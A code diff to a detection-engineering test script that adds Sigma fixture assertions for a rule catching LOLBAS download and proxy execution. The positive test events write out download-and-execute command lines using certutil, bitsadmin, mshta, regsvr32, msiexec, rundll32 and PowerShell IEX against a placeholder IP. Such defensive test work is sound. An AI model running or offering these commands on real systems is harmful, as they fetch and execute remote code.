@@ -18,13 +18,13 @@ from siem_export import FIELD_PROFILES, export_rules  # noqa: E402
 def verify_sigma_compilation() -> None:
     sigma_dir = ROOT / "detections" / "sigma"
     rules = SigmaCollection.load_ruleset([str(sigma_dir)])
-    assert len(rules.rules) == 10, f"expected 10 Sigma rules, got {len(rules.rules)}"
+    assert len(rules.rules) == 11, f"expected 11 Sigma rules, got {len(rules.rules)}"
     for profile in sorted(FIELD_PROFILES):
         exported = export_rules(sigma_dir, profile)
-        assert len(exported) == 10
+        assert len(exported) == 11
         for item in exported:
             assert item["queries"], f"empty compiled query for {item['title']} ({profile})"
-    print(f"[PASS] pySigma compiled 10/10 rules across {len(FIELD_PROFILES)} SIEM profiles ({', '.join(sorted(FIELD_PROFILES))})")
+    print(f"[PASS] pySigma compiled 11/11 rules across {len(FIELD_PROFILES)} SIEM profiles ({', '.join(sorted(FIELD_PROFILES))})")
 
 
 def match_sigma_selection(selection: dict, event: dict) -> bool:
@@ -92,7 +92,24 @@ def verify_sigma_fixtures() -> None:
     exfil = load_rule("exfiltration-tools.yml")
     assert match_sigma_selection(exfil["selection_original"], {"Image": r"C:\Temp\sync.exe", "OriginalFileName": "rclone.exe"})
 
-    print("[PASS] Sigma positive/negative fixture assertions verified (including ngrok, single-vendor impair, lateral movement, renamed PE)")
+    # 5. LOLBAS download/proxy execution: command-line indicators catch renamed
+    #    binaries; benign admin usage of the same binaries must not match.
+    lolbas = load_rule("lolbas-download-proxy-exec.yml")
+    assert match_sigma_selection(lolbas["selection_certutil_download"], {"Image": r"C:\Temp\svch0st.exe", "CommandLine": r"C:\Temp\svch0st.exe -urlcache -split -f http://203.0.113.9/payload.bin C:\Temp\payload.bin"})
+    assert match_sigma_selection(lolbas["selection_bitsadmin"], {"Image": r"C:\Windows\System32\bitsadmin.exe", "CommandLine": "bitsadmin /transfer job http://203.0.113.9/p.exe C:\\Temp\\p.exe"})
+    assert match_sigma_selection(lolbas["selection_mshta"], {"Image": r"C:\Windows\System32\mshta.exe", "CommandLine": "mshta http://203.0.113.9/a.hta"})
+    assert match_sigma_selection(lolbas["selection_mshta_renamed"], {"Image": r"C:\Temp\helper.exe", "OriginalFileName": "mshta.exe", "CommandLine": r"C:\Temp\helper.exe vbscript:Execute(\"CreateObject(\"\"Wscript.Shell\"\").Run \"\"cmd\"\":close\")"})
+    assert match_sigma_selection(lolbas["selection_rundll32"], {"Image": r"C:\Windows\System32\rundll32.exe", "CommandLine": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication\";document.write()"})
+    assert match_sigma_selection(lolbas["selection_regsvr32"], {"Image": r"C:\Windows\System32\regsvr32.exe", "CommandLine": "regsvr32 /s /n /u /i:http://203.0.113.9/file.sct scrobj.dll"})
+    assert match_sigma_selection(lolbas["selection_msiexec_remote"], {"Image": r"C:\Windows\System32\msiexec.exe", "CommandLine": "msiexec /quiet /i http://203.0.113.9/pkg.msi"})
+    ps_ev = {"Image": r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", "CommandLine": "powershell -nop -c IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a.ps1')"}
+    assert match_sigma_selection(lolbas["ps_download_method"], ps_ev) and match_sigma_selection(lolbas["ps_download_url"], ps_ev)
+    assert not match_sigma_selection(lolbas["selection_certutil_download"], {"Image": r"C:\Windows\System32\certutil.exe", "CommandLine": "certutil -hashfile C:\\file.txt SHA256"})
+    assert not match_sigma_selection(lolbas["selection_bitsadmin"], {"Image": r"C:\Windows\System32\bitsadmin.exe", "CommandLine": "bitsadmin /info job"})
+    ps_benign = {"Image": r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", "CommandLine": "powershell -c Get-ChildItem C:\\Reports"}
+    assert not (match_sigma_selection(lolbas["ps_download_method"], ps_benign) and match_sigma_selection(lolbas["ps_download_url"], ps_benign))
+
+    print("[PASS] Sigma positive/negative fixture assertions verified (including ngrok, single-vendor impair, lateral movement, renamed PE, LOLBAS download/proxy exec)")
 
 
 def verify_yara() -> None:
